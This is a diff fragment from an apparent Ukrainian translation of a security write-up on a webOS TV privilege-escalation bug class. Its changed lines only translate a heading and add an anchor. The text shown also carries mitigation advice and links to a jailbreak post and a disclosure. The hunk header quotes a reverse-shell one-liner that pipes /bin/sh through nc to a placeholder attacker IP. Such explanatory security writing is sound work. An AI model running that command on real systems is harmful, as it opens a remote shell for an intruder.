@@ -70,7 +70,7 @@ cat /tmp/f | /bin/sh -i 2>&1 | nc <ATTACKER-IP> 23231 > /tmp/f
 - Цей клас bugs виникає через довіру до значень, отриманих зі стану непривілейованого клієнта (TIDs), і їх прив’язування до привілейованих обробників сигналів або логіки.<sup>[[1]](#references)</sup>
 - Посильте захист, застосовуючи перевірку облікових даних на socket, валідуючи формати повідомлень і відокремлюючи привілейовані операції від зовнішніх ідентифікаторів потоків.
 
-## References
+## <span class="translation-source-anchor" id="references"></span>Джерела
 
 - [1] [Jailbreak webOS заради розваги (просто заради розваги)](https://ut.buglloc.com/2025/01/webos-jailbreak/)
 - [2] [Обхід каталогів, обхід автентифікації та повне захоплення пристрою LG WebOS TV (розкриття SSD)](https://ssd-disclosure.com/lg-webos-tv-path-traversal-authentication-bypass-and-full-device-takeover/)
